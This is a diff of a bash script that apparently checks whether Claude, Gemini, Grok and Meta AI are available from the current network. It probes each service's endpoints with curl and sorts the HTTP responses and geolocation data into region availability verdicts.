+    IFS='|' read -r st reg out_mth det <<<"$(classify_chatgpt_probe "$stack" "$mth" "$cc" "$c1" "$b1" "$c2" "$b2" "$rc1" "$rc2")"
+    write_media_res "$out" "$st" "$reg" "$out_mth" "$det"
 }
 
 probe_ai_claude() {
     local stack="$1" out="$2"
     local mth
-    mth=$(check_dns_unlock_method "claude.ai")
-    local api_res api_code web_url trace cc
-    api_res=$(curl_s "$stack" "https://api.anthropic.com/v1/messages" -sS --max-time 8 -A "$UA_CHROME" -w "\n%{http_code}" 2>/dev/null || true)
-    api_code=$(printf '%s' "$api_res" | tail -n 1 | tr -d '\r')
+    mth=$(check_dns_unlock_method "claude.ai" "$stack")
+    local api_res api_code api_body web_url trace cc rc=0
+    api_res=$(curl_s "$stack" "https://api.anthropic.com/v1/messages" -sS --max-time 8 -A "$UA_CHROME" -w "\n_CODE_:%{http_code}" 2>/dev/null) || rc=$?
+    api_code=$(printf '%s\n' "$api_res" | sed -n 's/^_CODE_:\([0-9]*\).*/\1/p' | tail -n 1)
+    api_body=$(printf '%s' "$api_res" | sed '/^_CODE_:/d')
     web_url=$(curl_s "$stack" "https://claude.ai/" -sL -o /dev/null --max-time 8 -A "$UA_CHROME" -w '%{url_effective}' 2>/dev/null || true)
     trace=$(curl_s "$stack" "https://claude.ai/cdn-cgi/trace" -sS --max-time 6 -A "$UA_CHROME" 2>/dev/null || true)
-    cc=$(printf '%s\n' "$trace" | sed -n 's/^loc=//p' | head -n 1)
+    cc=$(printf '%s\n' "$trace" | sed -n 's/^loc=//p' | head -n 1 | tr -d '\r')
+    cc="${cc^^}"
+    [[ "$cc" =~ ^(XX|ZZ|T1)$ ]] && cc=""
 
-    if [[ -z "$api_code" || "$api_code" == "000" ]] && [[ -z "$cc" ]]; then
-        write_media_res "$out" "bad" "" ""
+    if [[ -z "$api_code" || "$api_code" == "000" || $rc -eq 28 || $rc -eq 18 ]]; then
+        [[ "$stack" == "6" && ( -z "$api_code" || "$api_code" == "000" ) && -z "$cc" && ( $rc -eq 6 || $rc -eq 7 ) ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "$cc" ""
         return
     fi
-    if [[ "$web_url" == *"app-unavailable-in-region"* || "$api_res" == *"forbidden"* && "$api_code" == "403" ]]; then
+    if [[ "$api_code" == "429" ]]; then
+        write_media_res "$out" "limited" "$cc" "$mth"
+        return
+    fi
+    if [[ "$api_code" =~ ^(403|503)$ ]] && [[ "${api_body,,}" == *"just a moment..."* || "$api_body" == *"__cf_chl_"* || "$api_body" == *"/cdn-cgi/challenge-platform/"* ]]; then
+        write_media_res "$out" "captcha" "$cc" ""
+        return
+    fi
+    if [[ "$api_code" =~ ^5[0-9]{2}$ ]]; then
+        write_media_res "$out" "bad" "$cc" ""
+        return
+    fi
+    if [[ "$web_url" == *"app-unavailable-in-region"* ]] || { [[ "${api_body,,}" == *"forbidden"* ]] && [[ "$api_code" == "403" ]]; }; then
         [[ "$cc" == "CN" ]] && write_media_res "$out" "cn" "CN" "" || write_media_res "$out" "no" "$cc" ""
         return
     fi
@@ -9667,60 +13926,146 @@ probe_ai_claude() {
         CN) write_media_res "$out" "cn" "CN" ""; return ;;
         HK|MO|RU|BY|IR|KP|SY|CU) write_media_res "$out" "no" "$cc" ""; return ;;
     esac
-    if [[ "$api_code" == "405" || "$api_code" == "401" || "$api_code" == "400" ]]; then
+    if [[ "$api_code" == "405" || "$api_code" == "401" || "$api_code" == "400" ]] && \
+       jq -e 'type == "object" and (.type == "error" or (.error | type == "object")) and (((.error.type // "") | ascii_downcase) | IN("invalid_request_error", "authentication_error", "not_found_error", "method_not_allowed"))' <<<"$api_body" >/dev/null 2>&1; then
         write_media_res "$out" "yes" "$cc" "$mth"
-    elif [[ "$api_code" == "403" ]]; then
+    elif [[ "$api_code" == "403" || "$api_code" == "451" ]]; then
         write_media_res "$out" "no" "$cc" ""
     else
         write_media_res "$out" "bad" "$cc" ""
     fi
 }
 
+# Pure 3-state classifier for Gemini batchexecute RPC + /app HTTP response (status|region|method|loc_str)
+# Requires genuine gemini.google.com 200/RPC evidence; never lets google.com homepage footer fake unlock on 000/5xx.
+classify_gemini_probe() {
+    local stack="$1" mth="$2" cc="${3^^}" loc_str="$4" has_k4="${5:-0}" app_code="${6:-000}" app_url="$7" app_body="$8" raw_k4="$9" app_rc="${10:-0}"
+
+    ((app_rc == 28 || app_rc == 18)) && app_code="000"
+    if [[ -z "$app_code" || "$app_code" == "000" ]]; then
+        if [[ "$has_k4" != "1" && "$stack" == "6" && ( $app_rc -eq 6 || $app_rc -eq 7 ) ]]; then
+            printf 'noipv6|||\n'
+        elif [[ "$has_k4" == "1" ]]; then
+            printf 'bad|%s||%s\n' "$cc" "$loc_str"
+        else
+            printf 'bad|||\n'
+        fi
+        return 0
+    fi
+
+    if [[ "$app_code" =~ ^5[0-9]{2}$ ]]; then
+        printf 'bad|%s||%s\n' "$cc" "$loc_str"
+        return 0
+    fi
+    if [[ "$cc" == "CN" || "$app_url" == *"google.cn"* ]]; then
+        printf 'cn|CN||%s\n' "$loc_str"
+        return 0
+    fi
+    if [[ "$app_url" == *"google.com/sorry"* || "$raw_k4" == *"google.com/sorry"* || "$app_body" == *"g-recaptcha"* ]]; then
+        printf 'captcha|%s||%s\n' "$cc" "$loc_str"
+        return 0
+    fi
+    if [[ "$app_code" == "429" ]]; then
+        printf 'limited|%s||%s\n' "$cc" "$loc_str"
+        return 0
+    fi
+    if [[ "$app_url" == *"/faq"* || "$app_url" == *"unavailable"* || "$app_url" == *"support.google.com"* || \
+          "$app_code" == "403" || "$app_code" == "451" || \
+          "${app_body,,}" == *"gemini isn't currently supported in your country"* || \
+          "${app_body,,}" == *"gemini is not currently supported in your country"* ]]; then
+        printf 'no|%s||%s\n' "$cc" "$loc_str"
+        return 0
+    fi
+    case "$cc" in
+        HK|MO|RU|BY|IR|KP|SY|CU)
+            printf 'no|%s||%s\n' "$cc" "$loc_str"
+            return 0 ;;
+    esac
+    local app_url_lc="${app_url,,}"
+    if [[ -n "$app_url_lc" ]] && ! [[ "$app_url_lc" =~ ^https?://([^/?#]+\.)?google\.com([/:?#]|$) ]]; then
+        printf 'bad|||offsite_redirect\n'
+        return 0
+    fi
+    if [[ "$app_url_lc" == *"accounts.google."* || "$app_url_lc" == *"/servicelogin"* ]] || \
+       grep -qiE '<title>[^<]*Sign in' <<<"$app_body"; then
+        if [[ "$has_k4" != "1" ]]; then
+            printf 'bad|%s||%s\n' "$cc" "$loc_str"
+            return 0
+        fi
+    fi
+
+    local app_ok=0
+    if [[ "$app_code" == "200" && "$app_url_lc" != *"consent.google."* && "$app_url_lc" != *"accounts.google."* ]] && \
+       [[ "$app_body" == *"BardChatUi"* ]]; then
+        app_ok=1
+    fi
+    if ((app_ok == 1)); then
+        printf 'yes|%s|%s|%s\n' "$cc" "$mth" "$loc_str"
+    else
+        printf 'bad|%s||%s\n' "$cc" "$loc_str"
+    fi
+}
+
 probe_ai_gemini() {
     local stack="$1" out="$2"
     local mth
-    mth=$(check_dns_unlock_method "gemini.google.com")
-    local consent_ck="CONSENT=YES+cb.20220301-11-p0.en+FX+700"
-    local k4_f="${out}.k4" app_f="${out}.app"
+    mth=$(check_dns_unlock_method "gemini.google.com" "$stack")
+    local consent_ck="CONSENT=YES+cb.20220301-11-p0.en+FX+700; SOCS=CAISHAgBEhJnd3NfMjAyNDA1MTUtMF9SQzIaAmVuIAEaBgiAo_2xBg"
+    local k4_f="${out}.k4" k4_rc_f="${out}.k4rc" app_f="${out}.app" rc_f="${out}.rc"
 
     (
+        local krc=0
         curl_s "$stack" "https://gemini.google.com/_/BardChatUi/data/batchexecute?rpcids=K4WWud&hl=en" \
             -sS --max-time 10 -A "$UA_CHROME" \
             -H "Accept-Language: en-US,en;q=0.9" \
             -b "$consent_ck" \
-            --data-urlencode 'f.req=[[["K4WWud","[[0],[\"en-US\"]]",null,"generic"]]]' >"$k4_f" 2>/dev/null || true
+            --data-urlencode 'f.req=[[["K4WWud","[[0],[\"en-US\"]]",null,"generic"]]]' \
+            -w "\n_CODE_:%{http_code}" >"$k4_f" 2>/dev/null || krc=$?
+        printf '%d' "$krc" >"$k4_rc_f"
     ) &
     (
+        local rc=0
         curl_s "$stack" "https://gemini.google.com/app?hl=en" \
             -sSL --max-time 10 -A "$UA_CHROME" \
             -H "Accept-Language: en-US,en;q=0.9" \
             -b "$consent_ck" \
-            -w "\n_CODE_:%{http_code}|_URL_:%{url_effective}" >"$app_f" 2>/dev/null || true
+            -w "\n_CODE_:%{http_code}|_URL_:%{url_effective}" >"$app_f" 2>/dev/null || rc=$?
+        printf '%d' "$rc" >"$rc_f"
     ) &
     wait
 
-    local raw="" app_raw="" kline="" loc_str="" cc="" a3="" app_meta="" app_code="" app_url=""
+    local raw="" k4_code="" k4_body="" k4_rc=0 app_raw="" kline="" has_k4=0 loc_str="" cc="" a3="" app_meta="" app_code="000" app_url="" app_body="" app_rc=0
     [[ -f "$k4_f" ]] && raw=$(cat "$k4_f")
+    [[ -f "$k4_rc_f" ]] && k4_rc=$(cat "$k4_rc_f")
     [[ -f "$app_f" ]] && app_raw=$(cat "$app_f")
-    rm -f "$k4_f" "$app_f"
+    [[ -f "$rc_f" ]] && app_rc=$(cat "$rc_f")
+    rm -f "$k4_f" "$k4_rc_f" "$app_f" "$rc_f"
 
-    if [[ -n "$raw" ]]; then
-        kline=$(printf '%s\n' "$raw" | grep '"K4WWud"' | head -n 1)
-        if [[ -n "$kline" ]]; then
-            loc_str=$(printf '%s' "$kline" | jq -r '.[] | select(.[0]=="wrb.fr" and .[1]=="K4WWud") | .[2] | fromjson | .[0][0] // empty' 2>/dev/null | head -n 1 || true)
-            if [[ -z "$loc_str" ]]; then
-                loc_str=$(printf '%s' "$kline" | sed -n 's/.*\[\[\\"\([^\\"]*\)\\",\\"SWML_DESCRIPTION.*/\1/p' | head -n 1)
+    if [[ -n "$raw" ]] && ((k4_rc != 28 && k4_rc != 18)); then
+        k4_code=$(printf '%s\n' "$raw" | sed -n 's/^_CODE_:\([0-9]*\).*/\1/p' | tail -n 1)
+        k4_body=$(printf '%s' "$raw" | sed '/^_CODE_:/d')
+        if [[ -z "$k4_code" || "$k4_code" == "200" ]]; then
+            kline=$(printf '%s\n' "$k4_body" | grep '"K4WWud"' | head -n 1 || true)
+            if [[ -n "$kline" ]]; then
+                if jq -e '.[] | select(.[0]=="wrb.fr" and .[1]=="K4WWud" and (.[2] | type == "string") and ((.[2] | fromjson? | type) == "array") and ((.[2] | fromjson? | length) > 0))' <<<"$kline" >/dev/null 2>&1; then
+                    has_k4=1
+                    loc_str=$(printf '%s' "$kline" | jq -r '.[] | select(.[0]=="wrb.fr" and .[1]=="K4WWud") | .[2] | fromjson | .[0][0] // empty' 2>/dev/null | head -n 1 || true)
+                    if [[ -z "$loc_str" ]]; then
+                        loc_str=$(printf '%s' "$kline" | sed -n 's/.*\[\[\\"\([^\\"]*\)\\",\\"SWML_DESCRIPTION.*/\1/p' | head -n 1)
+                    fi
+                fi
             fi
         fi
     fi
 
     if [[ -n "$app_raw" ]]; then
-        app_meta=$(printf '%s\n' "$app_raw" | grep '^_CODE_:' | tail -n 1 | tr -d '\r')
+        app_meta=$(printf '%s\n' "$app_raw" | grep '^_CODE_:' | tail -n 1 | tr -d '\r' || true)
         if [[ "$app_meta" =~ ^_CODE_:([0-9]+)\|_URL_:(.*)$ ]]; then
             app_code="${BASH_REMATCH[1]}"
             app_url="${BASH_REMATCH[2]}"
         fi
-        a3=$(printf '%s' "$app_raw" | grep -oE ',2,1,200,"[A-Z]{3}"' | head -n 1 | cut -d'"' -f2)
+        app_body=$(printf '%s' "$app_raw" | sed '/^_CODE_:/d')
+        [[ "$app_code" == "200" ]] && a3=$(printf '%s' "$app_body" | grep -oE ',2,1,200,"[A-Z]{3}"' | head -n 1 | cut -d'"' -f2 || true)
     fi
 
     local cc_loc="" cc_a3=""
@@ -9728,7 +14073,8 @@ probe_ai_gemini() {
     [[ -n "$a3" ]] && cc_a3=$(iso3_to_iso2 "$a3")
     cc="${cc_loc:-$cc_a3}"
 
-    if [[ -z "$loc_str" && -z "$cc" ]]; then
+    # Only supplement missing geo display from google.com when gemini.google.com actually responded positively
+    if [[ -z "$loc_str" && -z "$cc" ]] && [[ $has_k4 -eq 1 || ( "$app_code" == "200" && "$app_body" == *"BardChatUi"* ) ]]; then
         local g_home g_foot
         g_home=$(curl_s "$stack" "https://www.google.com/?hl=en" -sSL --max-time 6 -A "$UA_CHROME" \
             -H "Accept-Language: en-US,en;q=0.9" -b "$consent_ck" 2>/dev/null || true)
@@ -9744,55 +14090,53 @@ probe_ai_gemini() {
         loc_str=$(LANG_CODE="en" iso2_to_display_name "$cc")
     fi
 
-    if [[ -z "$loc_str" && ( -z "$app_code" || "$app_code" == "000" ) ]]; then
-        write_media_res "$out" "bad" "" "" ""
-        return
-    fi
-
-    if [[ "$cc" == "CN" || "$app_url" == *"google.cn"* ]]; then
-        write_media_res "$out" "cn" "CN" "" "$loc_str"
-    elif [[ "$app_url" == *"google.com/sorry"* || "$raw" == *"google.com/sorry"* || "$app_code" == "429" ]]; then
-        write_media_res "$out" "captcha" "$cc" "" "$loc_str"
-    elif [[ "$app_url" == *"/faq"* || "$app_url" == *"unavailable"* || "$app_url" == *"support.google.com"* || "$app_code" == "403" || "$app_code" == "451" ]]; then
-        write_media_res "$out" "no" "$cc" "" "$loc_str"
-    else
-        case "$cc" in
-            MO|RU|BY|IR|KP|SY|CU)
-                write_media_res "$out" "no" "$cc" "" "$loc_str" ;;
-            *)
-                if [[ -n "$loc_str" || "$app_code" == "200" ]]; then
-                    write_media_res "$out" "yes" "$cc" "$mth" "$loc_str"
-                else
-                    write_media_res "$out" "bad" "$cc" "" "$loc_str"
-                fi
-                ;;
-        esac
-    fi
+    local st="" reg="" out_mth="" out_loc=""
+    IFS='|' read -r st reg out_mth out_loc <<<"$(classify_gemini_probe "$stack" "$mth" "$cc" "$loc_str" "$has_k4" "$app_code" "$app_url" "$app_body" "$raw" "$app_rc")"
+    write_media_res "$out" "$st" "$reg" "$out_mth" "$out_loc"
 }
 
 probe_ai_grok() {
     local stack="$1" out="$2"
     local mth
-    mth=$(check_dns_unlock_method "grok.com")
-    local api_code trace cc
-    api_code=$(curl_s "$stack" "https://api.x.ai/v1/models" -sS -o /dev/null --max-time 8 -A "$UA_CHROME" -w '%{http_code}' 2>/dev/null || true)
+    mth=$(check_dns_unlock_method "grok.com" "$stack")
+    local api_raw api_code="" api_body="" trace cc="" rc=0
+    api_raw=$(curl_s "$stack" "https://api.x.ai/v1/models" -sS --max-time 8 -A "$UA_CHROME" -w "\n_CODE_:%{http_code}" 2>/dev/null) || rc=$?
+    api_code=$(printf '%s\n' "$api_raw" | sed -n 's/^_CODE_:\([0-9]*\).*/\1/p' | tail -n 1)
+    api_body=$(printf '%s' "$api_raw" | sed '/^_CODE_:/d')
     trace=$(curl_s "$stack" "https://grok.com/cdn-cgi/trace" -sS --max-time 6 -A "$UA_CHROME" 2>/dev/null || true)
-    cc=$(printf '%s\n' "$trace" | sed -n 's/^loc=//p' | head -n 1)
+    cc=$(printf '%s\n' "$trace" | sed -n 's/^loc=//p' | head -n 1 | tr -d '\r')
+    cc="${cc^^}"
+    [[ "$cc" =~ ^(XX|ZZ|T1)$ ]] && cc=""
 
-    if [[ -z "$api_code" || "$api_code" == "000" ]]; then
-        write_media_res "$out" "bad" "" ""
+    if [[ -z "$api_code" || "$api_code" == "000" || $rc -eq 28 || $rc -eq 18 ]]; then
+        [[ "$stack" == "6" && ( -z "$api_code" || "$api_code" == "000" ) && -z "$cc" && ( $rc -eq 6 || $rc -eq 7 ) ]] && write_media_res "$out" "noipv6" "" "" || write_media_res "$out" "bad" "" ""
+        return
+    fi
+    if [[ "$api_code" == "429" ]]; then
+        write_media_res "$out" "limited" "$cc" "$mth"
+        return
+    fi
+    if [[ "$api_code" =~ ^(403|503)$ ]] && [[ "${api_body,,}" == *"just a moment..."* || "$api_body" == *"__cf_chl_"* || "$api_body" == *"/cdn-cgi/challenge-platform/"* ]]; then
+        write_media_res "$out" "captcha" "$cc" ""
+        return
+    fi
+    if [[ "$api_code" =~ ^5[0-9]{2}$ ]]; then
+        write_media_res "$out" "bad" "$cc" ""
         return
     fi
     case "$cc" in
         CN) write_media_res "$out" "cn" "CN" ""; return ;;
         RU|BY|IR|KP|SY|CU) write_media_res "$out" "no" "$cc" ""; return ;;
     esac
-    if [[ "$api_code" == "401" || "$api_code" == "200" || "$api_code" == "400" ]]; then
+    if [[ "$api_code" == "200" ]] && jq -e 'type == "object" and (.data | type) == "array"' <<<"$api_body" >/dev/null 2>&1; then
         write_media_res "$out" "yes" "$cc" "$mth"
-    elif [[ "$api_code" == "403" ]]; then
+    elif [[ "$api_code" == "401" || "$api_code" == "400" ]] && \
+         jq -e 'type == "object" and ((((.error | if type == "object" then (.message // .type // "") else (. // "") end) | tostring) + " " + ((.code // "") | tostring)) | ascii_downcase | (test("api[-_ ]?key|unauthorized|authentication|authorization|bearer|x-api-key|unauthenticated|missing credentials") and (test("unavailable|internal|gateway|timeout|50[0-9]|invalid parameter") | not)))' <<<"$api_body" >/dev/null 2>&1; then
+        write_media_res "$out" "yes" "$cc" "$mth"
+    elif [[ "$api_code" == "403" || "$api_code" == "451" ]]; then
         write_media_res "$out" "no" "$cc" ""
     else
-        write_media_res "$out" "limited" "$cc" "$mth"
+        write_media_res "$out" "bad" "$cc" ""
     fi
 }
 
@@ -9808,13 +14152,35 @@ extract_meta_ai_settings_query_id() {
     printf '%s' "$qid"
 }
 
-# Pure classifier for Meta AI unlock & Meta Geo probe (returns: st|reg|mth|ext)
-# Prefers real-browser POST /api/graphql (viewer.tosRegion / extensions.cause=geo_restricted)
-# over Twitterbot/1.0 homepage SSR, because crawler UAs bypass Meta's backend geo-restriction
-# check and can report isAllowed:true + tosRegion:ROW even on CN-tagged / geo-blocked IPs.
-classify_meta_ai_probe() {
-    local stack="$1" mth="$2" ig_cc="$3" gql_code="$4" gql_body="$5" ai_code="$6" ai_body="$7"
+# Extract Meta GeoIP country code
+extract_meta_geo_cc() {
+    local html="$1" geo_blocked="${2:-0}"
+    [[ -n "$html" ]] || return 0
+    local ads_cc="" def_cc=""
+    ads_cc=$(printf '%s' "$html" \
+        | grep -oE '"AdsCurrentUser",\[\],\{[^}]*"countryCode":"[A-Z]{2}"' \
+        | head -n 1 | grep -oE '[A-Z]{2}"$' | tr -d '"' || true)
+    def_cc=$(printf '%s' "$html" \
+        | grep -oE '"defaultCountry":"[A-Z]{2}"' \
+        | head -n 1 | grep -oE '[A-Z]{2}"$' | tr -d '"' || true)
+    if ((geo_blocked == 1)) && [[ -n "$def_cc" && "$def_cc" != "$ads_cc" ]]; then
+        case "$def_cc" in
+            CN|HK|MO|RU|BY|IR|KP|SY|CU|MM)
+                case "$ads_cc" in
+                    CN|HK|MO|RU|BY|IR|KP|SY|CU|MM) ;;
+                    *) printf '%s' "$def_cc"; return 0 ;;
+                esac ;;
+        esac
+    fi
+    printf '%s' "${ads_cc:-$def_cc}"
+}
 
+# Pure classifier for Meta AI unlock & Meta Geo probe (returns: st|reg|mth|ext)
+classify_meta_ai_probe() {
+    local stack="$1" mth="$2" fb_cc="$3" gql_code="$4" gql_body="$5" ai_code="$6" ai_body="$7" rc1="${8:-6}" rc2="${9:-6}"
+
+    ((rc1 == 28 || rc1 == 18)) && gql_code="000"
+    ((rc2 == 28 || rc2 == 18)) && ai_code="000"
     local gql_verdict="unknown" gql_tos_cc="" gql_cause="" gql_vtype="" gql_tos=""
     if [[ "$gql_code" == "429" ]]; then
         gql_verdict="limited"
@@ -9842,13 +14208,16 @@ classify_meta_ai_probe() {
         fi
     fi
 
-    local ssr_allowed="" ssr_tos_cc="" ssr_geo_blocked=0
-    if [[ -n "$ai_body" ]]; then
+    local ssr_allowed="" ssr_tos_cc="" ssr_geo_blocked=0 ssr_reason=""
+    if [[ "$ai_code" == "200" && -n "$ai_body" ]]; then
         ssr_allowed=$(printf '%s' "$ai_body" | grep -oE '\\?"isAllowed\\?":(true|false)' | head -n 1 | grep -oE '(true|false)' || true)
+        ssr_reason=$(printf '%s' "$ai_body" | grep -oE '\\?"blockReason\\?":\\?"[A-Za-z0-9_]+\\?"' | head -n 1 | sed -E 's/.*://; s/[\\"]//g' || true)
         ssr_tos_cc=$(printf '%s' "$ai_body" | grep -oE '\\?"isAllowed\\?":(true|false),\\?"blockReason\\?":[^,]+,\\?"tosRegion\\?":\\?"[A-Z]{2,3}\\?"' | head -n 1 | grep -oE '[A-Z]{2,3}\\?"$' | tr -d '\\"' || true)
         [[ "$ssr_tos_cc" == "UK" ]] && ssr_tos_cc="GB"
         [[ "$ssr_tos_cc" == "EU" || "$ssr_tos_cc" == "ROW" ]] && ssr_tos_cc=""
-        if [[ "$ssr_allowed" == "false" || "$ai_body" == *"AbraGeoBlockedErrorRoot"* || "${ai_body,,}" == *"not yet available in your country"* ]]; then
+        if [[ "$ai_body" == *"AbraGeoBlockedErrorRoot"* || "${ai_body,,}" == *"not yet available in your country"* ]]; then
+            ssr_geo_blocked=1
+        elif [[ "$ssr_allowed" == "false" ]] && ! [[ "${ssr_reason^^}" =~ ^(LOGIN_REQUIRED|AUTH_REQUIRED|UNAUTHENTICATED)$ ]]; then
             ssr_geo_blocked=1
         fi
     fi
@@ -9858,12 +14227,10 @@ classify_meta_ai_probe() {
     if [[ "$gql_verdict" == "allowed" ]]; then
         if [[ -n "$gql_tos_cc" ]]; then
             meta_cc="$gql_tos_cc"
-        elif [[ -n "$ig_cc" ]]; then
-            # Never stamp an unsupported/CN direct-IP Instagram country onto an unlocked Meta AI row
-            # (e.g. DNS-unlocked www.meta.ai over a CN/sanctioned egress IP)
-            case "$ig_cc" in
-                CN|MO|RU|BY|IR|KP|SY|CU) meta_cc="" ;;
-                *) meta_cc="$ig_cc" ;;
+        elif [[ -n "$fb_cc" ]]; then
+            case "$fb_cc" in
+                CN|MO|RU|BY|IR|KP|SY|CU|MM) meta_cc="" ;;
+                *) meta_cc="$fb_cc" ;;
             esac
         else
             meta_cc="$ssr_tos_cc"
@@ -9872,7 +14239,7 @@ classify_meta_ai_probe() {
         return 0
     fi
 
-    meta_cc="${ig_cc:-$tos_cc}"
+    meta_cc="${fb_cc:-$tos_cc}"
 
     if [[ "$gql_verdict" == "geo_blocked" ]]; then
         if [[ "$meta_cc" == "CN" ]]; then
@@ -9888,9 +14255,8 @@ classify_meta_ai_probe() {
         return 0
     fi
 
-    # Fallback when real-browser /api/graphql could not return a decisive verdict
     if [[ ( -z "$gql_code" || "$gql_code" == "000" ) && ( -z "$ai_code" || "$ai_code" == "000" ) ]]; then
-        if [[ "$stack" == "6" && -z "$meta_cc" ]]; then
+        if [[ "$stack" == "6" && -z "$meta_cc" && ( $rc1 -eq 6 || $rc1 -eq 7 ) && ( $rc2 -eq 6 || $rc2 -eq 7 ) ]]; then
             printf 'noipv6|||\n'
         else
             printf 'bad|%s||%s\n' "$meta_cc" "$meta_cc"
@@ -9907,21 +14273,20 @@ classify_meta_ai_probe() {
         return 0
     fi
 
-    # Never let crawler-UA SSR isAllowed:true override confirmed Meta GeoIP CN or sanctioned regions
     if [[ "$meta_cc" == "CN" ]]; then
         printf 'cn|CN||CN\n'
         return 0
     fi
     case "$meta_cc" in
-        MO|RU|BY|IR|KP|SY|CU)
+        MO|RU|BY|IR|KP|SY|CU|MM)
             printf 'no|%s||%s\n' "$meta_cc" "$meta_cc"
             return 0 ;;
     esac
 
-    if [[ "$ssr_allowed" == "true" ]]; then
+    if [[ "$ai_code" == "200" && "$ssr_allowed" == "true" ]]; then
         [[ -n "$ssr_tos_cc" ]] && meta_cc="$ssr_tos_cc"
         printf 'yes|%s|%s|%s\n' "$meta_cc" "$mth" "$meta_cc"
-    elif [[ "$ai_code" == "200" && ( "$ai_body" == *"KadabraRootContainer"* || "$ai_body" == *"AbraRoot"* ) ]]; then
+    elif [[ "$ai_code" == "200" && "$ssr_allowed" != "false" && ( "$ai_body" == *"KadabraRootContainer"* || "$ai_body" == *"AbraRoot"* ) ]]; then
         printf 'yes|%s|%s|%s\n' "$meta_cc" "$mth" "$meta_cc"
     elif [[ "$ai_code" == "403" || "$ai_code" == "451" || "$gql_code" == "403" || "$gql_code" == "451" ]]; then
         printf 'no|%s||%s\n' "$meta_cc" "$meta_cc"
@@ -9935,12 +14300,12 @@ classify_meta_ai_probe() {
 probe_ai_meta() {
     local stack="$1" out="$2"
     local mth
-    mth=$(check_dns_unlock_method "www.meta.ai")
+    mth=$(check_dns_unlock_method "www.meta.ai" "$stack")
     local default_qid="d5ff0463f8b75bb1fef52160099fcd8c"
-    local gql_f="${out}.gql" ai_f="${out}.ai" ig_f="${out}.ig"
+    local gql_f="${out}.gql" ai_f="${out}.ai" fb_f="${out}.fb" rc1_f="${out}.rc1" rc2_f="${out}.rc2"
 
     _fetch_meta_ai_graphql() {
-        local qid="$1" dst="$2"
+        local qid="$1" dst="$2" rcf="${3:-}" rc=0
         curl_s "$stack" "https://www.meta.ai/api/graphql" -sS --max-time 10 -A "$UA_CHROME" \
             -H "Content-Type: application/json" \
             -H "Accept: application/json" \
@@ -9951,37 +14316,37 @@ probe_ai_meta() {
             -H "Sec-CH-UA-Mobile: ?0" -H 'Sec-CH-UA-Platform: "Windows"' \
             -H "Sec-Fetch-Dest: empty" -H "Sec-Fetch-Mode: cors" -H "Sec-Fetch-Site: same-origin" \
             -d "{\"doc_id\":\"${qid}\",\"variables\":{}}" \
-            -w "\n%{http_code}" >"$dst" 2>/dev/null || true
+            -w "\n%{http_code}" >"$dst" 2>/dev/null || rc=$?
+        [[ -n "$rcf" ]] && printf '%d' "$rc" >"$rcf"
+        return 0
     }
 
     (
-        _fetch_meta_ai_graphql "$default_qid" "$gql_f"
+        _fetch_meta_ai_graphql "$default_qid" "$gql_f" "$rc1_f"
     ) &
     (
+        local rc=0
         curl_s "$stack" "https://www.meta.ai/" -sSL --max-time 10 -A "Twitterbot/1.0" \
             -H "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8" \
             -H "Accept-Language: en-US,en;q=0.9" \
-            -w "\n%{http_code}" >"$ai_f" 2>/dev/null || true
+            -w "\n%{http_code}" >"$ai_f" 2>/dev/null || rc=$?
+        printf '%d' "$rc" >"$rc2_f"
     ) &
     (
-        curl_s "$stack" "https://www.instagram.com/" -sSL --max-time 10 -A "$UA_CHROME" \
+        curl_s "$stack" "https://www.facebook.com/ads/library/" -sSL --compressed --max-time 10 \
+            -A "facebookexternalhit/1.1" \
             -H "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8" \
-            -H "Accept-Language: en-US,en;q=0.9" \
-            -H "Sec-CH-UA: $SEC_CH_UA" -H "Sec-CH-UA-Full-Version-List: $SEC_CH_UA_FULL_VERSION_LIST" \
-            -H "Sec-CH-UA-Mobile: ?0" -H 'Sec-CH-UA-Platform: "Windows"' \
-            -H "Sec-Fetch-Dest: document" -H "Sec-Fetch-Mode: navigate" -H "Sec-Fetch-Site: none" >"$ig_f" 2>/dev/null || true
+            -H "Accept-Language: en-US,en;q=0.9" >"$fb_f" 2>/dev/null || true
     ) &
     wait
 
-    local gql_resp="" resp="" ig_body="" gql_code="" gql_body="" code="" body="" ig_cc=""
+    local gql_resp="" resp="" fb_body="" gql_code="" gql_body="" code="" body="" fb_cc="" rc1=0 rc2=0
     [[ -f "$gql_f" ]] && gql_resp=$(cat "$gql_f")
     [[ -f "$ai_f" ]] && resp=$(cat "$ai_f")
-    [[ -f "$ig_f" ]] && ig_body=$(cat "$ig_f")
-    rm -f "$gql_f" "$ai_f" "$ig_f"
-
-    if [[ -n "$ig_body" ]]; then
-        ig_cc=$(printf '%s' "$ig_body" | sed -n 's/.*"PolarisSiteData",\[\],{[^}]*"country_code":"\([A-Z]\{2\}\)".*/\1/p' | head -n 1)
-    fi
+    [[ -f "$fb_f" ]] && fb_body=$(cat "$fb_f")
+    [[ -f "$rc1_f" ]] && rc1=$(cat "$rc1_f")
+    [[ -f "$rc2_f" ]] && rc2=$(cat "$rc2_f")
+    rm -f "$gql_f" "$ai_f" "$fb_f" "$rc1_f" "$rc2_f"
 
     if [[ -n "$resp" ]]; then
         code=$(printf '%s' "$resp" | tail -n 1 | tr -d '\r')
@@ -10011,8 +14376,15 @@ probe_ai_meta() {
         fi
     fi
 
+    local is_gql_blk=0
+    if [[ "${gql_body,,}" == *"geo_restricted"* || "${gql_body,,}" == *"geo_blocked"* || \
+          "${gql_body,,}" == *"country_blocked"* || "${gql_body,,}" == *"region_blocked"* ]]; then
+        is_gql_blk=1
+    fi
+    fb_cc=$(extract_meta_geo_cc "$fb_body" "$is_gql_blk")
+
     local verdict="" st="" reg="" out_mth="" ext=""
-    verdict=$(classify_meta_ai_probe "$stack" "$mth" "$ig_cc" "$gql_code" "$gql_body" "$code" "$body")
+    verdict=$(classify_meta_ai_probe "$stack" "$mth" "$fb_cc" "$gql_code" "$gql_body" "$code" "$body" "$rc1" "$rc2")
     IFS='|' read -r st reg out_mth ext <<<"$verdict"
     write_media_res "$out" "$st" "$reg" "$out_mth" "$ext"
 }
@@ -10069,13 +14441,17 @@ classify_google_web_response() {
     [[ "$reg" =~ ^(ZZ|XX|EU|AP)$ ]] && reg=""
 
     local loc_lc="${loc_hdr,,}"
-    if [[ "$code" == "429" || $sorry_hdr -eq 1 || "$loc_lc" == *"/sorry/"* || "$loc_lc" == *"/sorry?"* ]] || \
+    if [[ $sorry_hdr -eq 1 || "$loc_lc" == *"/sorry/"* || "$loc_lc" == *"/sorry?"* ]] || \
